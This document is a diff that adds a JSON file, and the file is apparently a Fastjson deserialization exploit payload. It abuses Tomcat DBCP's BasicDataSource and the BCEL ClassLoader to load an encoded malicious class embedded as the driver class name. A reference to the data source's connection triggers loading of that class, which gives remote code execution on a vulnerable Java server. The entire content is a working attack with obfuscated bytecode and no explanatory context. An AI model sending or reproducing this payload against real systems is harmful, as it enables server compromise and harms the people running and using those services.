@@ -1,0 +1,20 @@
+﻿{
+    "name":  {
+                 "@type":  "java.lang.Class",
+                 "val":  "org.apache.tomcat.dbcp.dbcp2.BasicDataSource"
+             },
+    "loader":  {
+                   "@type":  "java.lang.Class",
+                   "val":  "com.sun.org.apache.bcel.internal.util.ClassLoader"
+               },
+    "ds":  {
+               "@type":  "org.apache.tomcat.dbcp.dbcp2.BasicDataSource",
+               "driverClassLoader":  {
+                                         "@type":  "com.sun.org.apache.bcel.internal.util.ClassLoader"
+                                     },
+               "driverClassName":  "$$BCEL$$$l$8b$I$A$A$A$A$A$A$Am$90KO$c2$40$U$85$cf$f8$C$x$w$f8$7e$s$b8$SLj$5bD0jL$Uea$8c$Y0$baiB$eat$c0$92$b6C$da$Ru$ef$lr$a3$c6$85$3f$c0$le$9c$wQ$S$bd$8b$b9$f7f$besfr$de$3f$5e$df$A$e4$b1L$a0R$eei$9d$h$d7$d7$da$d6$bd$cb$z$5b$x$5b$a1h$85$dc$_y$b6Q$dc$da$un$e6u$7d$ab$b0a$iP$e6$c6$40$I$92$z$abci$ae$e57$b5$caU$8bQ$RC$3f$c1$40$89$db$8c$60h$d7$f1$j$b1G$Q$df$a5nw$ec$cfd$_$fe$95$N$f7$f0$R$94$c0$I$S$K$U$8c$S$a4$7e$f1$ea$8d$_$i$8f$c50N$a04$99$e8$ee$E$d3$99$ec$c9$ll$t$81$U$s$U$q1$f9$bf$cb$b4$fc$y$bbc$94$605$d3$p$af$89$c0$f1$9b$3b$bd$8eg$B$a7$y$M$a5$e3$y$e6$U$cc$60$9e$e0$81z$f6$ba$94$a75$9af$f4$9a$a7$cb$fb$b5$f3$e3Z$e5$b4$7ea$e4$8b$f5$83$d2$d1I$fd$acZ$a9$94$eb9$3dW$d0$8b$86$b1w$b8m$ea$b9s$ce$dd$d0$d4$LQL$e6$be$da$Ox$94$81$d9$e8$a6$ad$G$f2A$d6p$98k$9bmNU$c1$bc$b6y$h8$82$99$j$e9$ab$5e$c9$f4$p$Ro$ac$8b$3b$R$c7$oV$d0$87$BD$d5$H$99$p$e2$f2$i$94$5bJv$o$fb$e0$da3$c6$k$bf$808b$3f$d7$b3$S$8fj$e4$FS$93Xz$c2$c2$e57$84Ok$h$f4$5c$X$C$A$A"
+           },
+    "trigger":  {
+                    "$ref":  "$.ds.connection"
+                }
+}
